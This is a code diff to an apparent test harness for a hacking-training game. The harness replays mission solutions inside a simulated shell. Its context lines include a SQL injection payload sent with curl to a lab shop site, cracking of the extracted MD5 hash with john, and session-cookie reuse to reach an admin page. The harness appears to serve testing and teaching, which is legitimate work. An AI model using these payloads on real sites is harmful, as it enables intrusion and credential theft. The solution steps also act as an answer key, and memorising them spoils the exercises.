@@ -16,6 +16,7 @@ const { MISSIONS } = await import('../src/missions/missions.js');
 
 let bad = 0; const fail = (m) => { bad++; console.log('  FAIL ' + m); };
 const noGoal = MISSIONS.filter((m) => !m.goal && !GOALS[m.id]); if (noGoal.length) fail('missions without an expert goal: ' + noGoal.map((m) => m.id).join(', '));
+for (const m of MISSIONS) { const w = newWorld({ speed: 0.001 }); m.build(w); if (/undefined/.test(goalOf(m))) fail(`${m.id}: goal has a hole`); w.dispose(); }
 for (const m of MISSIONS) for (const i of GOALS[m.id]?.must || []) if (!m.steps[i]) fail(`${m.id}: must step ${i} does not exist`);
 
 const SOL = (c, hold) => [
@@ -38,7 +39,7 @@ async function play({ implant, mira, hold }) {
     const run = async (line) => { let o = ''; await sh.exec(line, { out: (s) => (o += s), prompt: async () => answers.shift() ?? null, clear() {}, edit() {} }); return (last = strip(o)); };
     for (const s of SOL(c, hold)[i]) {
       if (Array.isArray(s)) { answers = [...s[1]]; await run(s[0]); }
-      else if (s[0] === '?') ch.onLog?.(s.slice(1), runQuery(s.slice(1), w.events), p);
+      else if (s[0] === '?') ch.onLogQuery?.(s.slice(1), runQuery(s.slice(1), w.events), p);
       else if (s === '@crack') { await run(`curl -s "http://shop.tayri.lab/products?category=x' UNION SELECT name,password,role FROM users WHERE name='support' -- -"`); await run(`echo "support:${last.match(/[a-f0-9]{32}/)[0]}" > ~/case/support.hash`); await run('john --format=raw-md5 --wordlist=/usr/share/wordlists/common.txt ~/case/support.hash'); }
       else if (s === '@admin') { await run(`curl -s -i -d "user=support&pass=${c.facts.supportPw}" http://shop.tayri.lab/login`); await run(`curl -s -b "session=${last.match(/session=(\w+)/)[1]}" http://shop.tayri.lab/admin`); }
       else await run(s);
